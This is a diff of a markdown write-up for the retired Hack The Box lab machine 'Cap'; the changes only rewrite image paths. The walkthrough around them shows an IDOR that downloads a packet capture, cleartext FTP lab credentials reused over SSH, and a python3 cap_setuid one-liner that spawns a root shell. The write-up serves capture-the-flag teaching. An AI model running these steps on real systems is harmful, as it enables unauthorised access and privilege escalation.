@@ -12,7 +12,7 @@ icon: ship
 **TL;DR** — IDOR on `/data/{id}` → `0.pcap` leaks plaintext FTP creds (`nathan:Buck3tH4TF0RM3!`) → SSH reuse → `cap_setuid` on `python3.8` → `os.setuid(0)` → root
 {% endhint %}
 
-![Cap machine icon](<../../../../.gitbook/assets/Cap (1).png>)
+![Cap machine icon](<attachments/Cap.png>)
 
 | OS                   | Difficulty | Released   | Retired | CVE                    |
 | -------------------- | ---------- | ---------- | ------- | ---------------------- |
@@ -84,11 +84,11 @@ Found: `data` (302), `ip` (200, runs `ifconfig`), `capture` (redirects → `data
 
 Dashboard shows logged-in user `nathan`:
 
-![Dashboard showing logged-in user nathan](<../../../../.gitbook/assets/Cap-3 (1).png>)
+![Dashboard showing logged-in user nathan](<attachments/Cap-3.png>)
 
 "Security Snapshot" captures 5s of traffic, redirects to `/data/<id>` — plain incrementing integer, no ownership check:
 
-![Security Snapshot triggering a capture](<../../../../.gitbook/assets/Cap-7 (1).png>)
+![Security Snapshot triggering a capture](<attachments/Cap-7.png>)
 
 ***
 
@@ -97,14 +97,14 @@ Dashboard shows logged-in user `nathan`:
 * **Vuln / CVE:** IDOR on `/data/<id>` — no per-user authorisation on PCAP downloads.
 * **Why it works:** App authenticates but never checks whether the requesting session owns the resource ID. Current session was ID 2; ID 0 is an older/other capture with real traffic.
 
-![ID 0 showing 72 packets captured vs near-empty session IDs](<../../../../.gitbook/assets/Cap-8 (1).png>)
+![ID 0 showing 72 packets captured vs near-empty session IDs](<attachments/Cap-8.png>)
 
 ```sh
 curl http://$TARGET/data/0 -o loot/0.pcap
 wireshark loot/0.pcap   # filter: ftp → Follow TCP Stream
 ```
 
-![Wireshark TCP stream showing FTP login in cleartext](<../../../../.gitbook/assets/Cap-14 (1).png>)
+![Wireshark TCP stream showing FTP login in cleartext](<attachments/Cap-14.png>)
 
 ```
 USER nathan
@@ -138,7 +138,7 @@ getcap -r / 2>/dev/null          # hit:
 # /usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip
 ```
 
-![getcap output flagging python3.8](<../../../../.gitbook/assets/Cap-9 (1).png>)
+![getcap output flagging python3.8](<attachments/Cap-9.png>)
 
 ### Privilege Escalation Vector
 
@@ -146,7 +146,7 @@ getcap -r / 2>/dev/null          # hit:
 python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 ```
 
-![Root shell spawned via os.setuid(0)](<../../../../.gitbook/assets/Cap-10 (1).png>)
+![Root shell spawned via os.setuid(0)](<attachments/Cap-10.png>)
 
 Root shell as `root@cap`. Root flag: `/root/root.txt`
 
@@ -203,4 +203,4 @@ python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 
 ## Proof of Pwned
 
-![HTB Pwned screen — #58459, 25 Aug 2025, Retired](<../../../../.gitbook/assets/Cap-15 (1).png>)
+![HTB Pwned screen — #58459, 25 Aug 2025, Retired](<attachments/Cap-15.png>)
